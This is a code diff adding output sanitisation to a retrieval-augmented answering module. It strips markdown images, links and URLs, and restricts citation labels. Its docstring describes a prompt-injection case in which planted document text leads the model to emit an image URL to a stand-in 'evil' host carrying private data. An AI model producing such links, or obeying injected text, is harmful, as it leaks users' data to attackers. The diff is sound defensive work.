@@ -18,6 +18,19 @@ from retrieval.embed import Embedder
 from retrieval.search import Hit, keyword_search, vector_search
 
 _CITATION = re.compile(r"\[(S\d+)\]")
+_LABEL = re.compile(r"S\d+")
+_IMAGE = re.compile(r"!\[[^\]]*\]\([^)]*\)")
+_LINK = re.compile(r"\[([^\]]*)\]\([^)]*\)")
+_URL = re.compile(r"<?(?:https?|ftp)://[^\s>)]*>?|www\.[^\s>)]+", re.IGNORECASE)
+
+
+def sanitize_answer(text: str) -> str:
+    """Remove everything that can make a client fetch or link to an attacker-chosen URL (markdown images,
+    links, autolinks, bare URLs). Injected document text could otherwise steer the model into emitting
+    e.g. ![x](https://evil/?q=<private data>), which markdown renderers load automatically."""
+    text = _IMAGE.sub("", text)
+    text = _LINK.sub(lambda m: f"[{m.group(1)}]" if _LABEL.fullmatch(m.group(1)) else m.group(1), text)
+    return _URL.sub("[link removed]", text)
 
 
 @dataclass(frozen=True)
@@ -45,9 +58,11 @@ class Answer:
 def check_citations(raw: dict, labels: set[str]) -> tuple[str, list[str], list[str]]:
     """Return (answer text with invalid markers removed, valid labels in order of use, invalid labels)."""
     answer = raw.get("answer")
-    answer = answer.strip() if isinstance(answer, str) else ""
+    answer = sanitize_answer(answer.strip()) if isinstance(answer, str) else ""
     used = raw.get("used_sources")
-    used = [u for u in used if isinstance(u, str)] if isinstance(used, list) else []
+    # only strict labels (S1, S2...) are ever considered or displayed; anything else is dropped,
+    # so model-controlled strings cannot reach the UI through the "invalid citations" warning
+    used = [u for u in used if isinstance(u, str) and _LABEL.fullmatch(u)] if isinstance(used, list) else []
     mentioned = _CITATION.findall(answer) + used
     valid: list[str] = []
     invalid: list[str] = []
